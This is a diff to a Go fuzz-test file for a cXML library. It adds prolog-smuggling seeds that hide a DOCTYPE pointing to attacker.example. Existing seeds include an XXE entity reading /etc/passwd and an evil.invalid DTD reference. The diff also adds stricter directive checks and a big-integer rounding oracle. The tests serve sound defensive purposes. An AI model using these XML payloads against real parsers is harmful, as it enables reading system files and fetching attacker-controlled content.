@@ -4,6 +4,8 @@ import (
 	"bytes"
 	"encoding/xml"
 	"errors"
+	"io"
+	"math/big"
 	"strings"
 	"testing"
 
@@ -93,6 +95,8 @@ func FuzzInspectProlog(f *testing.F) {
 	f.Add([]byte(`<!DOCTYPE cXML [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]><cXML>&xxe;</cXML>`))
 	f.Add([]byte(`<!DOCTYPE foo SYSTEM "http://evil.invalid/a.dtd"><foo/>`))
 	f.Add([]byte(`<cXML payloadID="1" timestamp="t"><Request><ProfileRequest/></Request></cXML>`))
+	f.Add([]byte(`<?x <!--?><!DOCTYPE cXML SYSTEM "http://attacker.example/x.dtd"><!-- --><cXML payloadID="1" timestamp="t"><Request><ProfileRequest/></Request></cXML>`))
+	f.Add([]byte(`<?x <![CDATA[?><!DOCTYPE cXML SYSTEM "http://attacker.example/x.dtd"><!-- ]]> --><cXML payloadID="1" timestamp="t"><Request><ProfileRequest/></Request></cXML>`))
 
 	f.Fuzz(func(t *testing.T, data []byte) {
 		info, err := cxml.InspectProlog(data)
@@ -108,8 +112,33 @@ func FuzzInspectProlog(f *testing.F) {
 				t.Fatalf("expected ErrDTDProhibited/ErrMalformedXML, got %v", err)
 			}
 		}
-		if err == nil && len(info.Cleaned) == 0 {
-			t.Fatalf("InspectProlog returned nil error with empty Cleaned bytes")
+		if err == nil {
+			if len(info.Cleaned) == 0 {
+				t.Fatalf("InspectProlog returned nil error with empty Cleaned bytes")
+			}
+			dec := xml.NewDecoder(bytes.NewReader(info.Cleaned))
+			dec.Strict = true
+			dec.Entity = map[string]string{}
+			directives := 0
+			for {
+				tok, tErr := dec.Token()
+				if tErr == io.EOF {
+					break
+				}
+				if tErr != nil {
+					t.Fatalf("encoding/xml failed on InspectProlog-approved Cleaned bytes: %v", tErr)
+				}
+				if d, ok := tok.(xml.Directive); ok {
+					directives++
+					if directives > 1 {
+						t.Fatalf("InspectProlog allowed multiple XML directives")
+					}
+					ds := strings.ToLower(string(d))
+					if !strings.Contains(ds, "doctype cxml system") || !strings.Contains(ds, "xml.cxml.org/schemas/cxml/") {
+						t.Fatalf("InspectProlog allowed non-canonical directive: %q", string(d))
+					}
+				}
+			}
 		}
 	})
 }
@@ -216,5 +245,63 @@ func FuzzParseDecimalAndMoney(f *testing.F) {
 				t.Fatalf("money round-trip mismatch for %q (%s) -> %q: %d vs %d (%v)", raw, cur, formatted, min, minRound, err2)
 			}
 		}
+		if qE4, errQ := cxml.ParseDecimalE4(raw); errQ == nil {
+			scale := cxml.CurrencyScale(cur)
+			for _, mode := range []cxml.RoundingMode{cxml.RoundingHalfUp, cxml.RoundingHalfEven} {
+				got, errM := cxml.MultiplyQtyPriceMinorChecked(qE4, qE4, scale, mode)
+				want, wantErr := bigOracleMultiply(qE4, qE4, scale, mode)
+				if wantErr != (errM != nil) {
+					t.Fatalf("MultiplyQtyPriceMinorChecked(%d,%d,%d,%s) err=%v wantErr=%v", qE4, qE4, scale, mode, errM, wantErr)
+				}
+				if errM == nil && got != want {
+					t.Fatalf("MultiplyQtyPriceMinorChecked(%d,%d,%d,%s)=%d want=%d", qE4, qE4, scale, mode, got, want)
+				}
+			}
+		}
 	})
+}
+
+func bigOracleMultiply(qE4, pE4 int64, scale int, mode cxml.RoundingMode) (int64, bool) {
+	if qE4 == 0 || pE4 == 0 {
+		return 0, false
+	}
+	neg := (qE4 < 0) != (pE4 < 0)
+	var aq, ap uint64
+	if qE4 < 0 {
+		aq = uint64(-qE4)
+	} else {
+		aq = uint64(qE4)
+	}
+	if pE4 < 0 {
+		ap = uint64(-pE4)
+	} else {
+		ap = uint64(pE4)
+	}
+	num := new(big.Int).Mul(new(big.Int).SetUint64(aq), new(big.Int).SetUint64(ap))
+	pow := big.NewInt(1)
+	for i := 0; i < scale; i++ {
+		pow.Mul(pow, big.NewInt(10))
+	}
+	num.Mul(num, pow)
+	div := big.NewInt(100_000_000)
+	q, rem := new(big.Int).QuoRem(num, div, new(big.Int))
+	twice := new(big.Int).Mul(rem, big.NewInt(2))
+	cmp := twice.Cmp(div)
+	roundUp := false
+	if mode == cxml.RoundingHalfEven {
+		isOdd := new(big.Int).And(q, big.NewInt(1)).Int64() != 0
+		roundUp = cmp > 0 || (cmp == 0 && isOdd)
+	} else {
+		roundUp = cmp >= 0
+	}
+	if roundUp {
+		q.Add(q, big.NewInt(1))
+	}
+	if neg {
+		q.Neg(q)
+	}
+	if !q.IsInt64() {
+		return 0, true
+	}
+	return q.Int64(), false
 }
